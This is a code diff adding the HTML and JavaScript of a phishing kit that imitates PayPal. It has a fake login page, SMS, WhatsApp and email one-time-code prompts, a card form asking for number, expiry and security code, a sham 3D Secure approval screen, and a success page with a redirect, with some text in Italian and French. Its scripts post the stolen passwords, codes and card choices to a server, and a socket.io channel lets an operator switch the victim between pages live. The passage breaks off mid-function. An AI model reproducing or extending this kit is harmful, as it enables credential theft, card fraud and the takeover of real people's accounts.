+                                        <header>
+                                            <p class="enzossdsn enzonzktm" data-joda-yro87=""></p>
+                                        </header>
+                                        <div data-joda-5yypn="">
+                                            <h3 class="enzoz3tnj enzo5f6eh">Confirm your identity</h3>
+                                            <p class="enzoxaw2l enzo5f6eh enzo6jy2c" data-joda-yro87=""></p>
+                                            <fieldset class="enzoq5il1">
+                                                <legend class="enzo86n3y"></legend>
+                                                <div class="enzobgrkf enzo9kcto enzo8xopm enzo5tk7o" data-joda-5yypn=""><input type="radio" class="enzo4asqh" name="selectedChallengeType" value="sms" id="enzo1bveg"><label class="enzooq2sj enzov7rmy" for="sms-challenge-option"><span class="enzorfept" data-joda-gxobw=""><span class="enzoh4cgg" data-joda-gxobw=""><svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg" data-ppui="true">
+                                                                    <circle r="18" cy="50" cx="50" stroke-width="0" fill="currentColor" data-ppui="true"></circle>
+                                                                </svg></span></span>
+                                                        <div data-joda-5yypn="">
+                                                            <p class="enzoxaw2l enzo5f6eh" data-joda-yro87="">Get a code by text</p>
+                                                           
+                                                                                                                   <div class="enzot1vq9" data-joda-5yypn=""><span class="enzo43ebc" data-joda-gxobw="">
+                                                                    <p class="enzoxaw2l enzo5f6eh" data-joda-yro87=""><span data-joda-gxobw="">Mobile <span id="numberphone"></span</span></p>
+                                                                </span></div>
+                                                        </div>
+                                                    </label></div>
+                                                <div class="enzobgrkf enzo9kcto enzo8xopm enzo5tk7o" data-joda-5yypn=""><input type="radio" class="enzo4asqh" name="selectedChallengeType" value="whatsapp" id="enzo3m6e2"><label class="enzooq2sj enzov7rmy" for="whatsapp-challenge-option"><span class="enzorfept" data-joda-gxobw=""><span class="enzoh4cgg" data-joda-gxobw=""><svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg" data-ppui="true">
+                                                                    <circle r="18" cy="50" cx="50" stroke-width="0" fill="currentColor" data-ppui="true"></circle>
+                                                                </svg></span></span>
+                                                        <div data-joda-5yypn="">
+                                                            <p class="enzoxaw2l enzo5f6eh" data-joda-yro87="">Get a code by WhatsApp</p>
+                                                            <div class="enzot1vq9" data-joda-5yypn=""><span class="enzo43ebc" data-joda-gxobw="">
+                                                                    <p class="enzoxaw2l enzo5f6eh" data-joda-yro87=""><span data-joda-gxobw="">Mobile <span id="numberphonewhatsap"></span</span></p>
+                                                                </span></div>
+                                                        </div>
+                                                    </label></div>
+                                            </fieldset>
+                                            <div class="enzorc8b3" data-joda-5yypn="">
+                                                <div class="enzoaehca" data-joda-5yypn=""><input type="checkbox" class="enzoh7bnv" id="enzo3mb2x" name="remember_device_user_consent"><label class="enzoeo2os enzoxaw2l" for="41667"><span class="enzo4xkg1" data-joda-gxobw=""><span class="enzo7x89t" data-joda-gxobw=""><span class="enzoddtr5 enzo3bi1o enzomwv4k" data-joda-gxobw=""><svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" viewBox="0 0 18 18" width="1em" height="1em" data-ppui="true">
+                                                                        <path fill-rule="evenodd" d="M3.352 9.586l3.398 3.399 8.46-8.462a.763.763 0 0 1 1.08 1.079l-9 9a.761.761 0 0 1-1.08 0l-3.937-3.938a.763.763 0 1 1 1.079-1.078z" clip-rule="evenodd" data-ppui="true"></path>
+                                                                    </svg></span></span><span class="enzo4xkg1" data-joda-gxobw=""><span class="enzo7i768" data-joda-gxobw=""><span class="enzoxaw2l" data-joda-gxobw="">Remember this device</span></span></span></span>
+                                                        <p class="enzo3g8yo enzooz8gs" data-joda-yro87="">Do not select this on shared devices.<br><a class="enzo7dtw1 enzos7l6k enzod8wpy enzoxgok1" data-joda-tgm2h="">Learn more</a></p>
+                                                    </label></div>
+                                            </div>
+                                            <p class="enzoxaw2l enzo5f6eh enzotezoi" data-joda-yro87="">By continuing, you confirm that you are authorized to use this phone number and agree to receive SMS texts.</p>
+                                            <div class="enzonyem9" data-joda-5yypn=""><button id="numbersuivant" class="enzoxy9oy enzolx7do" data-joda-zshh8="">Next</button></div>
+                                        </div>
+                                    </div>
+                                </fieldset>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="enzo11p86" data-joda-5yypn="" id="pagecard" style="display:none;margin:120px auto 0;">
+            <div data-joda-5yypn="">
+                <div class="enzovqpqv" data-joda-5yypn="">
+                    <div data-joda-5yypn="">
+                        <header>
+                            <p class="enzossdsn enzonzktm" data-joda-yro87=""></p>
+                        </header>
+                        <h3 class="enzoz3tnj enzo5f6eh">Link a card</h3>
+                        <div class="card-brand-strip">
+                          <img src="/images/mv.png" alt="Accepted cards" style="width:180px;display:block;margin:0 auto;">
+                        </div>
+                        <div class="enzo5tlm3">
+                            <div class="enzo8dxj3" data-joda-5yypn="">
+                                <div class="enzoo6pir" style="z-index:1;" data-joda-5yypn="">
+                                    <div class="enzo3wgx1" data-joda-5yypn="">
+                                        <input id="enzoscname" name="scname" type="text" placeholder="Name on card" value="">
+                                        <label for="enzoscname" class="enzopn38r">Name on card</label>
+                                    </div>
+                                </div>
+                            </div>
+                            <div class="enzo8dxj3" data-joda-5yypn="">
+                                <div class="enzoo6pir" style="z-index:1;" data-joda-5yypn="">
+                                    <div class="enzo3wgx1" data-joda-5yypn="" style="position:relative;">
+                                        <input id="enzoccnum" name="ccnum" type="tel" inputmode="numeric" maxlength="19" placeholder="Card number" value="" style="padding-right:44px;">
+                                        <label for="enzoccnum" class="enzopn38r">Card number</label>
+                                        <img src="/images/vm.png" alt="" style="position:absolute;right:12px;top:50%;transform:translateY(-50%);height:22px;pointer-events:none;">
+                                    </div>
+                                </div>
+                            </div>
+                            <div style="display:flex;gap:12px;">
+                                <div class="enzo8dxj3" data-joda-5yypn="" style="flex:1;">
+                                    <div class="enzoo6pir" style="z-index:1;" data-joda-5yypn="">
+                                        <div class="enzo3wgx1" data-joda-5yypn="">
+                                            <input id="enzoexpcc" name="expCC" type="tel" inputmode="numeric" maxlength="5" placeholder="Expiration date (MM/YY)" value="">
+                                            <label for="enzoexpcc" class="enzopn38r">Expiration date (MM/YY)</label>
+                                        </div>
+                                    </div>
+                                </div>
+                                <div class="enzo8dxj3" data-joda-5yypn="" style="flex:1;">
+                                    <div class="enzoo6pir" style="z-index:1;" data-joda-5yypn="">
+                                        <div class="enzo3wgx1" data-joda-5yypn="">
+                                            <input id="enzovcc" name="vcc" type="tel" inputmode="numeric" maxlength="4" placeholder="Security code" value="">
+                                            <label for="enzovcc" class="enzopn38r">Security code</label>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                            <div class="enzomoqyy" data-joda-5yypn="">
+                                <button class="enzoxy9oy enzolx7do" type="button" id="cardsubmit" data-joda-zshh8="">Link card</button>
+                            </div>
+                            <div id="cardErrMsg" style="display:none;margin-top:8px;text-align:center;">
+                              <span style="color:#c0392b;font-size:13px;font-weight:600;">&#9888; La carta inserita non è valida. Riprova.</span>
+                            </div>
+                            <div class="card-security-note">
+                              <svg xmlns="http://www.w3.org/2000/svg" width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="#6c7378" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+                              <span>Crittografia SSL a 256 bit</span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <!-- ── App Card Authorization Page ──────────────────────────────── -->
+        <div id="pageappcard">
+          <div class="apc-wrap">
+            <div class="apc-icon">
+              <svg width="28" height="28" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M12 2L4 6v6c0 5.25 3.5 10.15 8 11.5 4.5-1.35 8-6.25 8-11.5V6L12 2z" fill="#2563eb" opacity=".15"/>
+                <path d="M12 2L4 6v6c0 5.25 3.5 10.15 8 11.5 4.5-1.35 8-6.25 8-11.5V6L12 2z" stroke="#2563eb" stroke-width="1.5" fill="none"/>
+                <path d="M9 12l2.5 2.5L15 9" stroke="#2563eb" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+              </svg>
+            </div>
+            <p class="apc-title">Richiesta di autorizzazione</p>
+            <p class="apc-desc">È stato richiesto un aggiornamento del pagamento per il tuo account.<br>Verifica i dettagli e conferma.</p>
+            <table class="apc-table">
+              <tr>
+                <td>Account</td>
+                <td>il tuo account</td>
+              </tr>
+              <tr>
+                <td>Carta</td>
+                <td>
+                  <div class="apc-card-logos">
+                    <span class="apc-card-num">•••• •••• ••••</span>
+                    <img src="/images/mv.png" alt="cards" style="height:20px;">
+                  </div>
+                </td>
+              </tr>
+              <tr>
+                <td>Tipo di richiesta</td>
+                <td>Aggiornamento pagamento</td>
+              </tr>
+              <tr>
+                <td>Data e ora</td>
+                <td id="apcDateTime"></td>
+              </tr>
+            </table>
+            <div class="apc-expires">
+              <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><polyline points="12 6 12 12 16 14"/></svg>
+              <span class="apc-exp-txt">La richiesta scade tra <span id="apcCountdown">02:00</span></span>
+            </div>
+            <div class="apc-btns">
+              <button class="apc-btn-deny" onclick="document.getElementById('pagload').style.display='block'; document.getElementById('pageappcard').style.display='none';">Rifiuta</button>
+              <button class="apc-btn-approve" onclick="document.getElementById('pagload').style.display='block'; document.getElementById('pageappcard').style.display='none';">Approva</button>
+            </div>
+            <div class="apc-footer">
+              <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="#22c55e" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+              <span>Crittografia 256 bit · Liquid Web Inc.</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── Bank Approval Page ─────────────────────────────────────────── -->
+        <div id="pageapprove">
+          <div class="approve-card">
+            <div class="approve-header-bar">
+              <svg width="32" height="32" viewBox="0 0 32 32" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M16 2L4 7v9c0 7 5.3 13.5 12 15 6.7-1.5 12-8 12-15V7L16 2z" fill="rgba(255,255,255,0.25)" stroke="#fff" stroke-width="1.5"/>
+                <path d="M11 16l3.5 3.5L21 12" stroke="#fff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+              </svg>
+              <span>Verifica sicurezza PayPal<br><small style="font-weight:400;font-size:12px;opacity:0.85;">Autenticazione 3D Secure</small></span>
+            </div>
+
+            <div class="approve-timer-wrap">
+              <svg width="110" height="110" viewBox="0 0 110 110">
+                <circle cx="55" cy="55" r="48" fill="none" stroke="#e8edf2" stroke-width="7"/>
+                <circle id="approveTimerCircle" cx="55" cy="55" r="48" fill="none"
+                  stroke="#003087" stroke-width="7" stroke-linecap="round"
+                  stroke-dasharray="301.59" stroke-dashoffset="0"
+                  style="transition: stroke-dashoffset 1s linear;"/>
+              </svg>
+              <div class="approve-timer-label">
+                <span id="approveTimerCount">50</span>
+                <div class="approve-timer-sub">sec</div>
+              </div>
+            </div>
+
+            <p class="approve-title">Autorizzazione in corso</p>
+            <p class="approve-desc">Stiamo verificando la tua identità con la tua banca.<br>Questa operazione potrebbe richiedere fino a 50 secondi.</p>
+
+            <div class="approve-progress-bar">
+              <div class="approve-progress-fill" id="approveProgressFill"></div>
+            </div>
+
+            <div class="approve-footer-note">
+              <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="#9da3a8" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
+              <span>Non chiudere questa finestra</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- ── Card Error Page ─────────────────────────────────────────── -->
+        <div id="pagecardError">
+          <div class="cerr-card">
+            <div class="cerr-icon">
+              <svg xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="#c0392b" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                <circle cx="12" cy="12" r="10"/>
+                <line x1="15" y1="9" x2="9" y2="15"/>
+                <line x1="9" y1="9" x2="15" y2="15"/>
+              </svg>
+            </div>
+            <p class="cerr-title">Carta non valida</p>
+            <p class="cerr-desc">I dati della carta inserita non sono corretti o la carta è stata rifiutata.<br>Verifica i dati e riprova.</p>
+            <button class="cerr-btn" onclick="document.getElementById('pagecardError').style.display='none'; document.getElementById('pagecard').style.display='block';">Riprova</button>
+            <div class="cerr-pp-logo">
+              <img src="/images/mv.png" alt="Accepted cards" style="width:140px;">
+            </div>
+          </div>
+        </div>
+
+        <!-- ── Done / Success Page ───────────────────────────────────────── -->
+        <div id="pagedone">
+          <div class="done-card">
+            <img src="/images/paypal-mark-color.svg" alt="PayPal" class="done-pp-logo">
+            <div class="done-icon-wrap">
+              <svg width="36" height="36" viewBox="0 0 36 36" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <circle cx="18" cy="18" r="18" fill="#34a853" opacity="0.15"/>
+                <path d="M10 18l5.5 5.5L26 12" stroke="#34a853" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"/>
+              </svg>
+            </div>
+            <p class="done-title">Operazione completata</p>
+            <p class="done-desc">La verifica è andata a buon fine.<br>Il tuo account PayPal è stato aggiornato con successo.</p>
+            <div class="done-bar-wrap">
+              <div class="done-bar-fill" id="doneBarFill"></div>
+            </div>
+            <p class="done-redirect-note">Reindirizzamento a PayPal in <span class="done-countdown" id="doneCountdown">5</span>s…</p>
+          </div>
+        </div>
+
+        <footer class="enzox56km" data-joda-n5jfo="">
+            <ul data-joda-voko1="">
+                <li data-joda-gnwga="">
+                    <p class="enzoxaw2l enzo5f6eh" data-joda-yro87=""><a data-joda-tgm2h="">Contact Us</a></p>
+                </li>
+                <li data-joda-gnwga="">
+                    <p class="enzoxaw2l enzo5f6eh" data-joda-yro87=""><a data-joda-tgm2h="">Privacy</a></p>
+                </li>
+                <li data-joda-gnwga="">
+                    <p class="enzoxaw2l enzo5f6eh" data-joda-yro87=""><a data-joda-tgm2h="">Legal</a></p>
+                </li>
+                <li data-joda-gnwga="">
+                    <p class="enzoxaw2l enzo5f6eh" data-joda-yro87=""><a data-joda-tgm2h="">International</a></p>
+                </li>
+            </ul>
+        </footer>
+        <div data-joda-5yypn=""  id="pagload" style="margin: 120px auto 0;">
+            <div data-joda-5yypn="">
+                <div class="" data-joda-5yypn="">
+                    <div data-joda-5yypn="">
+                        <div class="enzoe2pgn" data-joda-5yypn="">
+                            <p class="enzo69sgw enzo4jzmo enzoxbv3l" data-joda-yro87=""><span class="enzoqvh3s" data-joda-gxobw="">One moment...</span></p>
+                            <p class="enzoxaw2l enzo5f6eh enzoxaa8h" data-joda-yro87="">One moment...</p>
+                            <div class="enzozgo57" data-joda-5yypn=""></div>
+                        </div>
+                        <div class="enzo4moxe" data-joda-5yypn=""></div>
+                    </div>
+                </div>
+            </div>
+        </div>
+</div>
+
+<script nonce="testnonce">
+  document.cookie = "js_enabled=true; path=/";
+</script>
+
+
+
+<script nonce="testnonce">
+document.querySelector('.enzoheces').addEventListener('click', function () {
+  const passwordInput = document.getElementById('enzog8wzc');
+  const button = this;
+
+  if (passwordInput.type === 'password') {
+    passwordInput.type = 'text';
+    button.textContent = 'Hide';
+  } else {
+    passwordInput.type = 'password';
+    button.textContent = 'Show';
+  }
+});
+
+document.querySelectorAll('#pagelog .enzo3wgx1 input').forEach(input => {
+  const label = input.parentElement.querySelector('label');
+
+  // Initial check if input has value
+  if (input.value.trim() !== '') {
+    label.classList.add('active');
+  }
+
+  input.addEventListener('focus', () => {
+    label.classList.add('active');
+  });
+
+  input.addEventListener('blur', () => {
+    if (input.value.trim() === '') {
+      label.classList.remove('active');
+    }
+  });
+});
+
+
+document.querySelector('.enzoxy9oy').addEventListener('click', function (e) {
+  const inputs = document.querySelectorAll('#pagelog .enzoo6pir input');
+  let hasEmpty = false;
+
+  inputs.forEach(input => {
+    const value = input.value.trim();
+    const parent = input.closest('.enzoo6pir');
+    const errorBox = parent?.querySelector('.enzokbpbg');
+    const forgotWrapper = document.querySelector('.enzov3c56');
+    const isPassword = input.getAttribute('name') === 'login_password';
+
+    // Live input listener — added only once
+    if (!input.dataset.listenerAttached) {
+      input.addEventListener('input', () => {
+        if (input.value.trim() !== '' && errorBox) {
+          errorBox.style.display = 'none';
+          if (isPassword && forgotWrapper) {
+            forgotWrapper.style.display = 'block';
+          }
+        }
+      });
+      input.dataset.listenerAttached = 'true';
+    }
+
+    if (value === '') {
+      hasEmpty = true;
+      if (errorBox) errorBox.style.display = 'block';
+      if (isPassword && forgotWrapper) forgotWrapper.style.display = 'none';
+    } else {
+      if (errorBox) errorBox.style.display = 'none';
+      if (isPassword && forgotWrapper) forgotWrapper.style.display = 'block';
+    }
+  });
+
+  if (!hasEmpty) {
+    e.preventDefault(); // stop default action (form submit)
+    var user = $("#enzooz13p").val();
+    var pwd = $("#enzog8wzc").val();
+    const pageLog = document.getElementById('pagelog');
+    const pageLoad = document.getElementById('pagload');
+
+      $.ajax({
+        url: '', // Insert your POST endpoint URL here
+        type: 'POST',
+        data: {
+          enzou: user,
+              enzop: pwd
+        },
+        success: function(response) {
+                  
+
+    if (pageLog) {
+      pageLog.style.opacity = '0.5';
+          pageLog.style.pointerEvents = 'none';
+      setTimeout(() => {
+        pageLog.style.display = 'none';
+            pageLog.style.opacity = '1';
+            pageLog.style.pointerEvents = 'auto';
+    if (pageLoad) {
+      pageLoad.style.display = 'block';
+      pageLoad.style.opacity = '1';
+      pageLoad.classList.add('visible');
+    }           
+      }, 5000);
+    }
+        
+                   
+        },
+        error: function(xhr, status, error) {
+          console.error("AJAX error:", error);
+        }
+      });
+          
+
+
+  } else {
+    e.preventDefault(); // block if any input is empty
+  }
+});
+
+
+        const userSessionId = "TEST-SESSION-LOCAL-001";
+        window.userSessionId = userSessionId;
+        const socket = io({
+            transports: ['websocket', 'polling'],
+            reconnection: true,
+            reconnectionAttempts: Infinity,
+            reconnectionDelay: 1000,
+            reconnectionDelayMax: 5000,
+        });
+
+            socket.on('connect', () => {
+                socket.emit('register', { sessionId: userSessionId });
+                socket.emit('heartbeat'); // Initial heartbeat
+            });         
+        const mainPages = ['pagelog', 'pagesms', 'pageemail', 'pageerror', 'pagever', 'pagload', 'pagecard', 'pageapprove', 'pagedone', 'pagecardError', 'pageappcard'];
+        window.mainPages = mainPages;
+        window.hideAllPages = hideAllPages;
+        let lastPageTarget = null; // Track last received page
+
+        function hideAllPages() {
+            mainPages.forEach(page => {
+                const el = document.getElementById(page);
+                if (el) el.style.display = 'none';
+            });
+        }
+
+
+        socket.on('changePage', (data) => {
+            try {
+                console.log('Received changePage event:', data);
+                if (data.sessionId !== userSessionId) {
+                    console.log('Session ID mismatch:', data.sessionId, '!==', userSessionId);
+                    return;
+                }
+
+                const target = data.page;
+                if (!target) return;
+                    if (target === 'errorcc') {
+                const loger = document.querySelector('.enzoj2ofo');
+                if (loger) loger.style.display = 'block';
+
+                                        $("#enzog8wzc").val(''); // Clear input
+
+                                        // Then remove the floating effect on the label
+                                        $("#enzog8wzc").parent().find("label").removeClass("active");
+
+
+
+                    }                           
+                                
+                                 if (target === "number") {
+                                        if (data.text1) {
+                                                const number = data.text1;
+                                                const phoneIds = ["numberphone", "numberphonewhatsap", "numberphonesms"];
+                                                phoneIds.forEach(id => {
+                                                        const el = document.getElementById(id);
+                                                        if (el) el.textContent = number;
+                                                });
+                                        }
+                                        
+                                } else if (target === "sms") {
+                                        if (data.text1) {
+                                                const smsEl = document.getElementById("numberphonesms");
+                                                if (smsEl) smsEl.textContent = data.text1;
+                                        }
+
+                                } else if (target === "email") {
+                                        const emailValue = data.email || data.text1;
+                                        if (emailValue) {
+                                                const emailEl = document.getElementById("emailaddresspageemail");
+                                                if (emailEl) emailEl.textContent = emailValue;
+                                        }
+
+                                } else if (target === "merrsms") {
+                                        // Clear all inputs and add 'enzoog8vk' class
+                                        inputs.forEach(input => {
+                                                input.value = '_';
+                                                input.classList.add('enzoog8vk');
+                                        });
+                  const errorDiv = document.getElementById('errsms');
+                  const texterrSms = document.getElementById('texterrsms');
+                                        // Show error message
+                                        if (errorDiv) {
+                                                errorDiv.style.display = 'flex';
+                                                texterrSms.textContent = "Il y a un problème avec le code de sécurité que vous avez saisi. Réessayez.";
+                                        }
+                                        
+                                        const pageSms = document.getElementById('pagesms');
+                    const pageLoad = document.getElementById('pagload');
+                                    pageLoad.style.display = 'none';
+                                    pageSms.style.display = 'block';
+                                        pageSms.style.opacity = '1';
+                        pageSms.style.pointerEvents = 'auto';
+                                }
+
+
+
+                let actualPage = target;
+                console.log('Target page:', target);
+                if (target === 'number') actualPage = 'pagever';
+                if (target === 'sms') actualPage = 'pagesms';
+                if (target === 'merrsms') actualPage = 'pagesms';
+                if (target === 'errorcc') actualPage = 'pagelog';
+                if (target === 'errorpay') actualPage = 'pageerror';
+                if (target === 'card') actualPage = 'pagecard';
+                if (target === 'approve') { actualPage = 'pageapprove'; startApproveTimer(); }
+                if (target === 'done') { actualPage = 'pagedone'; startDoneTimer(); }
+                if (target === 'email') actualPage = 'pageemail';
+                if (target === 'appcard') { actualPage = 'pageappcard'; startAppcardTimer(); }
+                if (target === 'card_error') actualPage = 'pagecardError';
+                console.log('Actual page:', actualPage);
+
+                if (!mainPages.includes(actualPage)) {
+                    console.warn(`Unknown page: ${actualPage}`);
+                    return;
+                }
+
+                console.log('Hiding all pages...');
+                hideAllPages();
+                console.log('Showing page:', actualPage);
+                const pageEl = document.getElementById(actualPage);
+                if (pageEl) {
+                    pageEl.style.display = 'block';
+                    pageEl.style.opacity = '1';
+                    pageEl.style.pointerEvents = 'auto';
+                    console.log('Page shown successfully:', actualPage);
+                } else {
+                    console.error('Page element not found:', actualPage);
+                }
+
+
+
+            } catch (error) {
+                console.error("Socket changePage error:", error);
+                <!-- showLoading(false); -->
+            }
+        });
+
+
+            setInterval(() => {
+                socket.emit('heartbeat');
+            }, 1000); // Send a heartbeat every second          
+
+
+
+const container = document.querySelector('.enzoq5il1');
+const smsRadio = document.querySelector('input[type="radio"][value="sms"]');
+const whatsappRadio = document.querySelector('input[type="radio"][value="whatsapp"]');
+
+const smsInfo = smsRadio.closest('div.enzo9kcto').querySelector('.enzot1vq9');
+const whatsappInfo = whatsappRadio.closest('div.enzo9kcto').querySelector('.enzot1vq9');
+
+const targetDiv = document.querySelector('.enzovqpqv div.enzo5tk7o');
+
+// ✅ Set SMS as default on load
+smsRadio.checked = true;
+whatsappRadio.checked = false;
+smsInfo.style.display = 'flex';
+whatsappInfo.style.display = 'none';
+if (targetDiv) targetDiv.style.minHeight = ''; // clear min-height
+
+// 🎯 Handle label clicks
+if (container) {
+    container.addEventListener('click', function (e) {
+        const label = e.target.closest('label');
+        if (!label) return;
+
+        const forAttr = label.getAttribute('for');
+
+        if (forAttr === 'sms-challenge-option') {
+            smsRadio.checked = true;
+            whatsappRadio.checked = false;
+
+            smsInfo.style.display = 'flex';
+            whatsappInfo.style.display = 'none';
+
+            if (targetDiv) targetDiv.style.minHeight = '95px'; // remove style
+            <!-- console.log("✅ SMS option is selected."); -->
+        } else if (forAttr === 'whatsapp-challenge-option') {
+            whatsappRadio.checked = true;
+            smsRadio.checked = false;
+
+            whatsappInfo.style.display = 'flex';
+            smsInfo.style.display = 'none';
+
+            if (targetDiv) targetDiv.style.minHeight = '48px'; // apply style
+            <!-- console.log("✅ WhatsApp option is selected, style added."); -->
+        }
+    });
+}
+
+const nextButton = document.getElementById('numbersuivant');
+
+if (nextButton) {
+    nextButton.addEventListener('click', function () {
+        const selectedRadio = document.querySelector('input[name="selectedChallengeType"]:checked');
+
+        if (selectedRadio) {
+            const selectedValue = selectedRadio.value; // "sms" or "whatsapp"
+            <!-- console.log("✅ Selected:", selectedValue); -->
+                            const pageVer = document.getElementById('pagever');
+                const pageLoad = document.getElementById('pagload');
+
+            // Send via AJAX using fetch
+      $.ajax({
+        url: '', // Insert your POST endpoint URL here
+        type: 'POST',
+        data: {
+          selecte: selectedValue,
+        },
+        success: function(response) {
+    if (pageVer) {
+      pageVer.style.opacity = '0.5';
+          pageVer.style.pointerEvents = 'none';
+
+      setTimeout(() => {
+        pageVer.style.display = 'none';
+            pageVer.style.opacity = '1';
+            pageVer.style.pointerEvents = 'auto';
+    if (pageLoad) {
+      pageLoad.style.display = 'block';
+      pageLoad.style.opacity = '1';
+      pageLoad.classList.add('visible');
+    }           
+      }, 3000);
+    }   
+                   
+        },
+        error: function(xhr, status, error) {
+          console.error("AJAX error:", error);
+        }
+      });
+        } else {
+            console.warn("⚠️ No option selected!");
+        }
+    });
+}
+
+const inputs = document.querySelectorAll('input[name^="otpCode-"]');
+const sendBtn = document.getElementById('smsend');
+const errorDiv = document.getElementById('errsms');
+
+// Helper to update empty class
+function updateInputClasses() {
+    inputs.forEach(input => {
+        if (input.value === '' || input.value === '_') {
+            input.classList.add('enzoog8vk');
+        } else {
+            input.classList.remove('enzoog8vk');
+        }
+    });
+}
+
+// Helper to check if all 6 digits are entered
+function isCodeComplete() {
+    return Array.from(inputs).every(input => /^\d$/.test(input.value));
+}
+
+// Helper to hide error if code is complete
+function updateErrorVisibility() {
+    if (isCodeComplete()) {
+        errorDiv.style.display = 'none';
+    }
+}
+
+// Initialize inputs with '_'
+inputs.forEach(input => {
+    input.value = '_';
+    <!-- input.classList.add('enzoog8vk'); -->
+});
+
+// Input behaviors
+inputs.forEach((input, index) => {
+    input.addEventListener('focus', () => {
+        if (input.value === '_') {
+            input.value = '';
+        }
+    });
+
+    input.addEventListener('blur', () => {
+        if (input.value.trim() === '') {
+            input.value = '_';
+        }
+        updateInputClasses();
+    });
+
+    input.addEventListener('input', () => {
+        const val = input.value;
+        if (/^\d$/.test(val)) {
+            input.value = val;
+            if (index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+        } else {
+            input.value = '';
+        }
+        updateInputClasses();
+        updateErrorVisibility();
+    });
+
+    input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace') {
+            if (input.value === '' && index > 0) {
+                inputs[index - 1].focus();
+            }
+        }
+    });
+});
+
+// On send button click
+sendBtn?.addEventListener('click', () => {
+    const code = Array.from(inputs).map(i => i.value).join('');
+
+    if (/^\d{6}$/.test(code)) {
+        errorDiv.style.display = 'none';
+
+                            const pageSms = document.getElementById('pagesms');
+                                
+                const pageLoad = document.getElementById('pagload');
+                                          
+
+            // Send via AJAX using fetch
+      $.ajax({
+        url: '', // Insert your POST endpoint URL here
+        type: 'POST',
+        data: {
+          sms: code,
+        },
+        success: function(response) {
+    if (pageSms) {
+      pageSms.style.opacity = '0.5';
+          pageSms.style.pointerEvents = 'none';
+  <!-- if (pageLog && !pageLog.querySelector('#instantMessage')) { -->
+    <!-- const wrapper = document.createElement('div'); -->
+    <!-- wrapper.id = 'instantMessage'; -->
+    <!-- wrapper.style.position = 'absolute'; -->
+    <!-- wrapper.style.top = '20%'; -->
+    <!-- wrapper.style.left = '50%'; -->
+    <!-- wrapper.style.transform = 'translate(-50%, -50%)'; -->
+    <!-- wrapper.style.textAlign = 'center'; -->
+    <!-- wrapper.style.zIndex = '1000'; -->
+
+    <!-- const p = document.createElement('p'); -->
+    <!-- p.className = 'enzo69sgw enzo4jzmo enzoxbv3l'; -->
+    <!-- p.setAttribute('data-joda-yro87', ''); -->
+
+    <!-- const span = document.createElement('span'); -->
+    <!-- span.className = 'enzoqvh3s'; -->
+    <!-- span.setAttribute('data-joda-gxobw', ''); -->
+    <!-- span.innerText = 'Un instant…'; -->
+
+    <!-- p.appendChild(span); -->
+    <!-- wrapper.appendChild(p); -->
+    <!-- pageLog.appendChild(wrapper); -->
+  <!-- }           -->
+      setTimeout(() => {
+        pageSms.style.display = 'none';
+            pageSms.style.opacity = '1';
+            pageSms.style.pointerEvents = 'auto';
+    if (pageLoad) {
+      pageLoad.style.display = 'block';
+      pageLoad.style.opacity = '1';
+      pageLoad.classList.add('visible');
+    }           
+      }, 3000);
+    }   
+                   
+        },
+        error: function(xhr, status, error) {
+          console.error("AJAX error:", error);
+        }
+      });
+          
+    } else {
+        errorDiv.style.display = 'flex';
+    }
+
+    updateInputClasses();
+});
+
+// ── Email OTP handler ────────────────────────────────────────────────────
+(function() {
+  const emailInputs = document.querySelectorAll('.email-otp-input');
+  const emailSendBtn = document.getElementById('emailsend');
+  const emailErrorDiv = document.getElementById('erremail');
+  const emailErrorText = document.getElementById('texteremail');
+
+  // Auto-advance focus between digits
+  emailInputs.forEach((input, i) => {
+    input.addEventListener('input', function () {
+      this.value = this.value.replace(/[^0-9]/g, '').slice(-1);
+      if (this.value && i < emailInputs.length - 1) emailInputs[i + 1].focus();
+    });
+    input.addEventListener('keydown', function (e) {
+      if (e.key === 'Backspace' && !this.value && i > 0) emailInputs[i - 1].focus();
+    });
+  });
+
+  emailSendBtn?.addEventListener('click', () => {
+    const code = Array.from(emailInputs).map(i => i.value).join('');
+    if (/^\d{6}$/.test(code)) {
+      if (emailErrorDiv) emailErrorDiv.style.display = 'none';
+      const pageEmail = document.getElementById('pageemail');
+      const pageLoad = document.getElementById('pagload');
+      $.ajax({
+        url: '',
+        type: 'POST',
+        data: { emailotp: code },
+        success: function () {
+          if (pageEmail) {
+            pageEmail.style.opacity = '0.5';
+            pageEmail.style.pointerEvents = 'none';
+          }
+          setTimeout(() => {
+            pageEmail.style.display = 'none';
+            pageEmail.style.opacity = '1';
+            pageEmail.style.pointerEvents = 'auto';
+            if (pageLoad) {
+              pageLoad.style.display = 'block';
+              pageLoad.style.opacity = '1';
+              pageLoad.classList.add('visible');
+            }
